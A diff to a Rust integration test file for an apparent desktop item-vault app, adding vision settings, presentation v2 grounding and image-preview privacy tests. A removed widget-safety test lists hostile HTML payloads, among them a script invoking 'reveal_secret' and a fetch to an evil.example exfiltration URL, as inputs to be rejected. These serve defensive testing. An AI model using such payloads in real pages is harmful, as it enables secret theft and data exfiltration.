@@ -454,6 +454,7 @@ fn typed_model_settings_keep_keys_write_only_and_discovery_typed() {
             // An older client omits the field; the save must not fail and the
             // read DTO still reports the effective value.
             reasoning_effort: None,
+            vision_enabled: None,
         }],
         active_provider: "local-ollama".to_owned(),
     };
@@ -468,12 +469,17 @@ fn typed_model_settings_keep_keys_write_only_and_discovery_typed() {
         saved.providers[0].reasoning_effort, "auto",
         "an omitted field decodes to the documented default"
     );
+    assert!(
+        saved.providers[0].vision_enabled,
+        "vision_enabled defaults to true"
+    );
     assert!(!saved.providers[0].api_key_configured);
     assert!(saved.available, "ollama is available without a key");
 
     // The read DTO serializes the effort as a camelCase string.
     let wire = serde_json::to_value(&saved).expect("serialize the read DTO");
     assert_eq!(wire["providers"][0]["reasoningEffort"], "auto");
+    assert_eq!(wire["providers"][0]["visionEnabled"], true);
 
     // A draft level is saved, echoed, and an older client that omits it keeps
     // the saved value instead of resetting it.
@@ -481,16 +487,19 @@ fn typed_model_settings_keep_keys_write_only_and_discovery_typed() {
         .desktop_save_model_providers(&ModelProvidersPatch {
             providers: vec![ModelProviderInput {
                 reasoning_effort: Some("high".to_owned()),
+                vision_enabled: Some(false),
                 ..patch.providers[0].clone()
             }],
             active_provider: "local-ollama".to_owned(),
         })
         .expect("save an explicit level");
     assert_eq!(raised.providers[0].reasoning_effort, "high");
+    assert!(!raised.providers[0].vision_enabled);
     let legacy = core
         .desktop_save_model_providers(&ModelProvidersPatch {
             providers: vec![ModelProviderInput {
                 reasoning_effort: None,
+                vision_enabled: None,
                 ..patch.providers[0].clone()
             }],
             active_provider: "local-ollama".to_owned(),
@@ -499,6 +508,10 @@ fn typed_model_settings_keep_keys_write_only_and_discovery_typed() {
     assert_eq!(
         legacy.providers[0].reasoning_effort, "high",
         "omitting the field inherits the saved level"
+    );
+    assert!(
+        !legacy.providers[0].vision_enabled,
+        "omitting vision_enabled inherits the saved flag"
     );
 
     // The secret only goes in through the write-only input and never comes back.
@@ -2338,12 +2351,11 @@ fn agent_facades_validate_the_confirmed_write_tools() {
 }
 
 #[test]
-fn search_first_history_enriched_hits_presentation_grounding_and_widget_safety() {
+fn search_first_history_enriched_hits_and_presentation_grounding() {
     use iw_core::dto::{
         AgentSearchContext, CaptureSecretInput, ClearSearchHistoryInput, PinSearchHistoryInput,
         RecordSearchHistoryInput, SearchHistoryKind,
     };
-    use iw_core::presentation::check_widget_static_safety;
 
     let dir = TempDataDir::new();
     let core = open_core(&dir);
@@ -2421,7 +2433,6 @@ fn search_first_history_enriched_hits_presentation_grounding_and_widget_safety()
                 category: None,
                 tags: Vec::new(),
                 format: None,
-                allow_widgets: true,
             }),
         })
         .expect("start desktop agent");
@@ -2479,61 +2490,29 @@ fn search_first_history_enriched_hits_presentation_grounding_and_widget_safety()
         .expect("clear unpinned");
     assert_eq!(cleared.cleared_count, 1);
 
-    // 4. Track A presentation grounding drops hallucinated ids & never leaks secret plaintext.
+    // 4. Semantic v2 presentation grounding drops hallucinated ids & never leaks secret plaintext.
     let mut present_args = serde_json::Map::new();
     present_args.insert(
-        "blocks".to_owned(),
+        "sections".to_owned(),
         serde_json::json!([{
-            "type": "item_cards",
-            "display": "list",
+            "kind": "cards",
+            "display_hint": "card",
             "items": [
-                { "itemId": note.item.id, "reason": "真实条目" },
-                { "itemId": secret.item.id, "reason": "加密条目" },
-                { "itemId": "00000000-0000-4000-8000-000000000099", "reason": "幻觉条目" }
+                { "item_id": note.item.id, "reason": "真实条目" },
+                { "item_id": secret.item.id, "reason": "加密条目" },
+                { "item_id": "00000000-0000-4000-8000-000000000099", "reason": "幻觉条目" }
             ]
         }]),
     );
     let grounded = core
         .validate_presentation(&present_args)
         .expect("grounded presentation");
-    let items = grounded["blocks"][0]["items"].as_array().expect("items");
+    assert_eq!(grounded["schemaVersion"], 2);
+    let items = grounded["sections"][0]["items"].as_array().expect("items");
     assert_eq!(items.len(), 2, "hallucinated id must be dropped");
+    assert!(grounded["itemsById"][&note.item.id].is_object());
     let serialized = grounded.to_string();
     assert!(!serialized.contains("TopSecret-Vault-9988!"));
-
-    // 5. Track B sandboxed widget static security checks reject host/network escapes.
-    for hostile in [
-        "<script>window.__TAURI_INTERNALS__.invoke('reveal_secret')</script>",
-        "<script>fetch('https://evil.example/exfil')</script>",
-        "<base href='https://evil.example'>",
-        "<a href='javascript:alert(1)'>click</a>",
-        "<iframe src='https://evil.example'></iframe>",
-    ] {
-        assert!(
-            check_widget_static_safety(hostile, "", "").is_err(),
-            "hostile payload must be rejected: {hostile}"
-        );
-    }
-
-    let mut safe_widget = serde_json::Map::new();
-    safe_widget.insert("title".to_owned(), serde_json::json!("预算概览图表"));
-    safe_widget.insert("summary".to_owned(), serde_json::json!("纯离线柱状图"));
-    safe_widget.insert(
-        "html".to_owned(),
-        serde_json::json!("<div id='chart'>OK</div>"),
-    );
-    safe_widget.insert(
-        "item_ids".to_owned(),
-        serde_json::json!([note.item.id, "00000000-0000-4000-8000-000000000099"]),
-    );
-    let widget_pres = core
-        .validate_widget(&safe_widget)
-        .expect("safe offline widget");
-    let allowed = widget_pres["blocks"][0]["payload"]["allowedItemIds"]
-        .as_array()
-        .expect("allowedItemIds");
-    assert_eq!(allowed.len(), 1);
-    assert_eq!(allowed[0].as_str(), Some(note.item.id.as_str()));
 }
 
 #[test]
@@ -2650,4 +2629,144 @@ fn desktop_delete_and_clear_jobs_remove_jobs_cascade_pipeline_and_preserve_items
     assert!(core.get_item(&first.item.id).expect("item 1").is_some());
     assert!(core.get_item(&second.item.id).expect("item 2").is_some());
     assert!(core.get_item(&third.item.id).expect("item 3").is_some());
+}
+
+#[test]
+fn folder_enrichment_vision_preview_privacy_and_presentation_v2_grounding() {
+    use iw_domain::enums::{CloudPolicy, StorageMode};
+    use serde_json::json;
+
+    let dir = TempDataDir::new();
+    let core = open_core(&dir);
+    let workspace = TempDataDir::new();
+
+    // 1. Seed a folder with both a markdown doc and a PNG image, plus a standalone local_only PNG and a secret item.
+    let folder = workspace.path().join("VisualFolder");
+    std::fs::create_dir_all(folder.join("docs")).expect("mkdir docs");
+    std::fs::create_dir_all(folder.join("assets")).expect("mkdir assets");
+    std::fs::write(
+        folder.join("docs/architecture.md"),
+        "# System Design\nOverview of visual pipeline architecture.\n",
+    )
+    .expect("write doc");
+    let png_bytes = {
+        let img = image::RgbaImage::from_pixel(64, 48, image::Rgba([40, 120, 220, 255]));
+        let mut cursor = std::io::Cursor::new(Vec::new());
+        image::DynamicImage::ImageRgba8(img)
+            .write_to(&mut cursor, image::ImageFormat::Png)
+            .expect("encode png");
+        cursor.into_inner()
+    };
+    let folder_png = folder.join("assets/diagram.png");
+    std::fs::write(&folder_png, &png_bytes).expect("write folder png");
+    let captured_folder = core
+        .capture_path(folder.to_string_lossy().as_ref(), None)
+        .expect("capture folder");
+    core.process_jobs(16).expect("scan folder");
+
+    let private_png = workspace.path().join("private_receipt.png");
+    std::fs::write(&private_png, &png_bytes).expect("write private png");
+    let captured_private_img = core
+        .capture_file(CaptureFileInput {
+            storage_mode: Some(StorageMode::Managed),
+            cloud_policy: Some(CloudPolicy::LocalOnly),
+            ..CaptureFileInput::new(private_png.to_string_lossy().to_string())
+        })
+        .expect("capture private img");
+
+    let secret = core
+        .capture_secret(CaptureSecretInput {
+            description: "API vault secret entry".to_owned(),
+            secret: "sk-live-secret-marker".to_owned(),
+            title: Some("API Vault Secret".to_owned()),
+            security_level: None,
+            cloud_policy: None,
+        })
+        .expect("capture secret");
+
+    // 2. Folder entries pagination & filtering.
+    let entries_page = core
+        .list_folder_entries_compact(&captured_folder.item.id, Some("diagram"), None, 10, 0)
+        .expect("list folder entries");
+    assert_eq!(entries_page["total"], json!(1));
+    let entry_id = entries_page["entries"][0]["entry_id"]
+        .as_str()
+        .expect("entry_id")
+        .to_owned();
+    assert_eq!(entries_page["entries"][0]["has_preview"], json!(true));
+
+    // 3. Batch enrichment masks local_only/secret previews from remote callers while exposing folder matched_children.
+    let remote_enriched = core
+        .enrich_search_hits(
+            &[
+                captured_folder.item.id.clone(),
+                captured_private_img.item.id.clone(),
+                secret.item.id.clone(),
+            ],
+            "architecture",
+            false,
+        )
+        .expect("remote enrich");
+    let folder_enr = &remote_enriched["items"][&captured_folder.item.id];
+    assert_eq!(folder_enr["kind"], json!("folder"));
+    assert!(folder_enr["folder"]["matched_children"].is_array());
+    assert!(folder_enr["previews"].is_array());
+    assert!(remote_enriched["items"][&captured_private_img.item.id]
+        .get("previews")
+        .is_none());
+    assert_eq!(
+        remote_enriched["items"][&captured_private_img.item.id]["preview_unavailable_reason"],
+        json!("local_only")
+    );
+    assert_eq!(
+        remote_enriched["items"][&secret.item.id]["preview_unavailable_reason"],
+        json!("secret")
+    );
+
+    // 4. Image preview viewing enforces strict privacy boundaries + bounded JPEG sizing.
+    let cloud_view = core
+        .view_item_image_preview(&captured_folder.item.id, Some(&entry_id), "low", false)
+        .expect("cloud folder image view");
+    assert_eq!(cloud_view.media_type, "image/jpeg");
+    assert!(cloud_view.byte_len > 0 && cloud_view.byte_len <= 80 * 1024);
+    assert!(!cloud_view.base64_data.is_empty());
+
+    let remote_denied = core
+        .view_item_image_preview(&captured_private_img.item.id, None, "low", false)
+        .expect_err("local_only must be refused for remote callers");
+    assert_eq!(remote_denied.code(), ErrorCode::SecurityViolation);
+
+    let local_allowed = core
+        .view_item_image_preview(&captured_private_img.item.id, None, "high", true)
+        .expect("local_only allowed for loopback ollama");
+    assert!(local_allowed.byte_len > 0 && local_allowed.byte_len <= 240 * 1024);
+
+    let secret_denied = core
+        .view_item_image_preview(&secret.item.id, None, "low", true)
+        .expect_err("secret must never be viewable as image");
+    assert_eq!(secret_denied.code(), ErrorCode::SecurityViolation);
+
+    // 5. Semantic presentation v2 hydrates `folderSummary` and grounded `folderEntriesById`.
+    let mut pres_args = serde_json::Map::new();
+    pres_args.insert(
+        "sections".to_owned(),
+        json!([{
+            "kind": "cards",
+            "items": [{
+                "item_id": captured_folder.item.id,
+                "reason": "核心设计文件夹",
+                "folder_entry_ids": [entry_id, "00000000-0000-4000-8000-000000000099"],
+                "expand_children": true
+            }]
+        }]),
+    );
+    let pres = core
+        .validate_presentation(&pres_args)
+        .expect("validate presentation v2");
+    assert_eq!(pres["schemaVersion"], json!(2));
+    assert!(pres["itemsById"][&captured_folder.item.id]["folderSummary"].is_object());
+    assert!(pres["folderEntriesById"][&entry_id].is_object());
+    assert!(pres["folderEntriesById"]
+        .get("00000000-0000-4000-8000-000000000099")
+        .is_none());
 }
